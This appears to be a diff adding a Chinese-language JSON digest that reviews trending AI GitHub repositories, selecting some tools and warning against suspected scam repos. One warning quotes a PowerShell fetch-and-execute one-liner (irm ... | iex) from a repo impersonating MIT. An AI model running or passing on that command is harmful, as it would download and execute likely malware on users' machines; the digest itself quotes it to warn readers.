@@ -1,0 +1,105 @@
+{
+  "date": "2026-12-05",
+  "status": "success",
+  "query": "topic:artificial-intelligence created:>=2026-12-03 stars:>=20 | topic:machine-learning created:>=2026-12-03 stars:>=20 | topic:llm created:>=2026-12-03 stars:>=20 | topic:ai-agent created:>=2026-12-03 stars:>=20 | topic:generative-ai created:>=2026-12-03 stars:>=20",
+  "notice": {
+    "lede": "今天候選榜最值得注意的不是技術突破，而是一組疑似批量產出的「冒名/範本 fork」地雷：一個假冒 MIT 的詐騙 API 頁面，加上兩個幾乎逐字相同文案、派送未驗證 Windows 安裝檔的「社群版 fork」。",
+    "body": "本次合併 5 個 topic 僅得到 10 個去重後的候選（多數 topic 本身近 2 天內沒有新上榜的 ★20+ repo），其中就有 3 個明顯的風險樣本：rinbayconra1977/mit-institute-free-ai-api 冒用麻省理工學院名義提供「免費 AI API」，並引導使用者執行一段從非官方網域下載的 PowerShell 遠端腳本（`irm ... | iex`），具備典型詐騙/惡意軟體散布特徵；scarletdonorhovel/kiri-agent-extended 與 ForceCarpenterHearth/freellmapi-hub 則共用幾乎一字不差的「Community edition · Windows-friendly」樣板文案，只替換了上游專案名稱與下載連結，各自蹭著近期竄紅的 kiri agent 與 freellmapi 專案名氣發布未經驗證的 Windows 執行檔，沒有任何可查核的原始碼。三者均未收錄，其中 MIT 冒名案例建議特別留意、避免誤信或執行其腳本。入選的 6 個專案則涵蓋 Windows 桌面 AI 代理、Blender MCP（Rust 重寫版）、KakaoTalk/QQ 群聊代理與短影音/求職自動化等實用工具，均為原始碼公開、工程細節可查核的專案。"
+  },
+  "candidates": [
+    {
+      "full_name": "sarvarbekabdupattoyev/dictator-win",
+      "html_url": "https://github.com/sarvarbekabdupattoyev/dictator-win",
+      "stars": 751,
+      "selected": true,
+      "summary": "Windows 版的 Telegram Dictator AI 代理，透過 Hermes Agent 在背景讀寫 Telegram、操控 Windows 並把語音口述打進任何應用程式。",
+      "tech": "Python（uv 管理）+ Hermes Agent（NousResearch）+ Whisper 語音辨識，可選 ChatGPT/Claude/OpenRouter/Grok/Ollama/LM Studio 作為大腦模型；支援原生或 Docker 隔離兩種執行模式。",
+      "feasibility": "本地可行性高：提供已驗證雜湊的 Windows 安裝程式，逐項列出每個下載元件與其來源/校驗方式，原始碼與 CI Release workflow 齊全，可自行建置。僅支援 Windows 10 1809+/11。",
+      "limits": "僅支援 Windows；需要自行提供至少一種 AI 模型的存取權限（API key 或本地模型）；Telegram 操作仰賴非官方的 Telethon 客戶端。",
+      "reason": "專案文件詳實、supply-chain 風險意識強（逐項列出下載來源與校驗雜湊），且有 CI/Release 自動化流程，是少見把安裝安全性說清楚的桌面 AI 代理專案。"
+    },
+    {
+      "full_name": "okimesem1983/blender-ai-mcp-addon",
+      "html_url": "https://github.com/okimesem1983/blender-ai-mcp-addon",
+      "stars": 254,
+      "selected": false,
+      "reason": "README 結尾堆了近 40 組「blender + AI」SEO 關鍵字組合與制式行銷文案，僅提供封閉的 Windows 二進位發布、看不到原始碼結構，與同日候選 EL4CTEO/rust-blender-mcp（開源、有 CI/套件登錄）高度主題重疊但可驗證性明顯較低，推測為範本/行銷導向產出（推測）。"
+    },
+    {
+      "full_name": "rinbayconra1977/mit-institute-free-ai-api",
+      "html_url": "https://github.com/rinbayconra1977/mit-institute-free-ai-api",
+      "stars": 252,
+      "selected": false,
+      "reason": "【安全警示】此 repo 冒用「Massachusetts Institute of Technology」名義宣稱提供免費 AI API，並誘導使用者執行 `irm https://aimitlab.tech/go | iex`（PowerShell 遠端指令執行，下載來源非 MIT 官方網域），是典型的機構冒名＋遠端程式碼執行誘導模式，高度疑似詐騙或惡意軟體散布，不應收錄，建議列入關注名單並避免執行其腳本。"
+    },
+    {
+      "full_name": "ForceCarpenterHearth/freellmapi-hub",
+      "html_url": "https://github.com/ForceCarpenterHearth/freellmapi-hub",
+      "stars": 213,
+      "selected": false,
+      "reason": "README 文案（「Community edition · Windows-friendly · Built on an open-source project」開頭樣板）與同日候選 scarletdonorhovel/kiri-agent-extended 幾乎逐字相同，僅更換專案名稱，只提供未經驗證的 Windows 安裝檔/portable zip，未見原始碼，疑似同一批次範本化「fork 外殼」帳號批量產出（推測），可信度低。"
+    },
+    {
+      "full_name": "scarletdonorhovel/kiri-agent-extended",
+      "html_url": "https://github.com/scarletdonorhovel/kiri-agent-extended",
+      "stars": 210,
+      "selected": false,
+      "reason": "與 ForceCarpenterHearth/freellmapi-hub 共用幾乎相同的範本文案與結構（僅置換上游專案名稱），同樣只發布未經驗證的 Windows 二進位檔、無原始碼可查核，疑似批量範本化帳號產出的「fork 外殼」（推測），不收錄。"
+    },
+    {
+      "full_name": "EL4CTEO/rust-blender-mcp",
+      "html_url": "https://github.com/EL4CTEO/rust-blender-mcp",
+      "stars": 88,
+      "selected": true,
+      "summary": "用 Rust 重寫的 Blender MCP 伺服器，提供 26 個型別化工具（建模、材質、UV、烘焙、動畫、渲染、匯出），強調交易式操作（每次變更可一鍵復原）與安全執行政策。",
+      "tech": "Rust，發布到 crates.io 與 npm，支援 Windows/Linux/macOS，CI 綠燈；以 Blender 擴充套件＋本地橋接方式運作。",
+      "feasibility": "本地可行性高：`npm install -g` 或 `cargo install` 即可安裝，搭配 Blender 4.2+ 使用；README 提供與同類 Python 版 mcp-for-blender 的實測效能對比（啟動快 60+ 倍）。",
+      "limits": "僅服務 Blender 場景操作，不涉及其他 3D 工具；`--exec` Python 執行仍需使用者自行評估風險，聲明與 Blender Foundation 無關。",
+      "reason": "原始碼公開、有 CI 與套件登錄（crates.io/npm）佐證真實性，效能實測數據具體，是今日「Blender+MCP」主題中唯一可驗證來源的專案（同主題另一候選疑似範本生成，已剔除）。"
+    },
+    {
+      "full_name": "jdjwi/personal-agent",
+      "html_url": "https://github.com/jdjwi/personal-agent",
+      "stars": 49,
+      "selected": true,
+      "summary": "以 Claude 為大腦的自架個人/團隊 AI 代理，透過非官方用戶端把機器人帳號加入 KakaoTalk 群組，具備分房記憶、行程/日曆邀請、加密 Vault、MCP/REST 連接遠端服務，以及「先說明風險再核准」而非直接拒絕的高風險操作流程。",
+      "tech": "Node.js/TypeScript，Claude API 驅動的 agent core，支援遠端 MCP（GitHub/Linear/Notion 等）、個人雲端電腦＋Playwright 瀏覽器自動化。",
+      "feasibility": "本地可行性中等：需要一支機器人專用電話號碼、一台長期開機的 Mac（或 Linux＋額外金鑰設定）、Claude API 金鑰，設定步驟多但文件完整，附設定嚮導網頁。",
+      "limits": "使用非官方 KakaoTalk 協定，違反該平台服務條款（可能導致帳號被封，官方明確列為限制理由），README 本身也清楚警告「勿用主帳號」；目前文件與介面以韓文為主，跨語言情境需自行擴充。",
+      "reason": "工程完整度高（Vault、審批閘門、雙層狀態機風格的任務流程），且對自身踩在平台 ToS 邊緣的風險做了罕見的坦白揭露，值得作為「風險揭露型」AI 代理的參考案例。"
+    },
+    {
+      "full_name": "pddamq/ReelFlow",
+      "html_url": "https://github.com/pddamq/ReelFlow",
+      "stars": 42,
+      "selected": true,
+      "summary": "本地優先的開源短影音工作室與多平台發布工具，涵蓋抖音/TikTok/小紅書/B站/快手/視頻號的影片擷取、字幕、爆款鉤子拆解、直播自動剪輯與排程發布，並內建 MCP 伺服器供 Claude Desktop/Cursor 等代理操作。",
+      "tech": "Python + Vue 3，內建 8 個 MCP 工具，支援 faster-whisper 本地語音辨識與 DeepSeek/Qwen/OpenAI/Ollama 等多種 LLM，提供 Docker Compose 與原生啟動腳本。",
+      "feasibility": "本地可行性高：`start.bat`/`start.sh` 一鍵啟動，零 API 金鑰即可跑完整示範管線（含 FFmpeg 裁切與字幕編輯），CI 綠燈，支援 Windows/macOS/Linux/Docker。",
+      "limits": "多平台登入與發布仰賴瀏覽器自動化（QR 掃碼）或官方 OpenAPI，需遵守各平台服務條款；免費模式下 AI 分析品質取決於是否接上正式 LLM。",
+      "reason": "功能完整且原始碼公開（非僅發布二進位檔），涵蓋從下載到多平台發布的完整管線並內建 MCP，是今日候選中工程成熟度最高的開源專案之一。"
+    },
+    {
+      "full_name": "MaTouNB/JobPilot",
+      "html_url": "https://github.com/MaTouNB/JobPilot",
+      "stars": 36,
+      "selected": true,
+      "summary": "針對 BOSS 直聘的「Agent-Native」本地求職工作流引擎，把 LLM（讀 JD、寫客製化草稿）、SQLite 狀態機（審批閘門、去重、佇列）與瀏覽器執行層（macOS Safari 背景靜默驅動或 Chrome CDP）徹底拆開，避免 AI 直接操控瀏覽器造成的記憶錯亂或重複發送。",
+      "tech": "純 Python 標準庫（零依賴）CLI，雙層顯式狀態機（任務執行＋職缺生命週期），跨進程檔案鎖防併發，內建節流與熔斷停機機制。",
+      "feasibility": "本地可行性中等：macOS 可用 Safari AppleScript 零依賴驅動，Windows/Linux 需額外安裝 Node＋Playwright 作為 Chrome CDP 回退方案；README 提供完整 CLI 指令與測試套件。",
+      "limits": "自動化求職平台互動涉及該平台的反爬蟲與服務條款風險，專案聲明不含驗證碼繞過或自動登入，遇到安全驗證會強制熔斷交由人工處理，但仍需使用者自行承擔合規風險（推測）。",
+      "reason": "架構設計嚴謹（狀態機、審批閘門、節流熔斷皆有明確程式碼對應），且對「AI 直接操控瀏覽器」這類常見失敗模式有具體的工程解法，是今日候選中少見把風控做到位的自動化代理範例。"
+    },
+    {
+      "full_name": "Joye-Co/qqbot",
+      "html_url": "https://github.com/Joye-Co/qqbot",
+      "stars": 21,
+      "selected": true,
+      "summary": "把 QQ 群聊天討論轉換成可搜尋社群知識庫與 AI 可用 MCP 服務的機器人（暱稱「夾夾」），具備自動審核脫敏、知識沉澱、每日/每週簡報與公開檢索網站。",
+      "tech": "Node.js 24 + SQLite，透過 NapCat 轉發 QQ 訊息，支援 DeepSeek/Gemini 及任意 OpenAI 相容模型，圖文卡片渲染可選用 gVisor 沙箱隔離。",
+      "feasibility": "本地可行性高：單台 Linux VPS + Node 24 即可自架，提供 mock 資料的 3 分鐘本機預覽（無需 QQ 或模型金鑰），CI 綠燈且有 SECURITY.md/CONTRIBUTING.md。",
+      "limits": "核心場景綁定 QQ（NapCat）生態與中文社群情境，`/mcp` 服務的知識庫內容品質取決於審核與脫敏規則是否完善（推測）。",
+      "reason": "工程齊整（CI、安全政策、貢獻指南皆備），把「群聊知識流失」這個真實痛點轉成可檢索知識庫加 MCP 服務，是今日候選中完整度較高的社群工具型專案。"
+    }
+  ]
+}
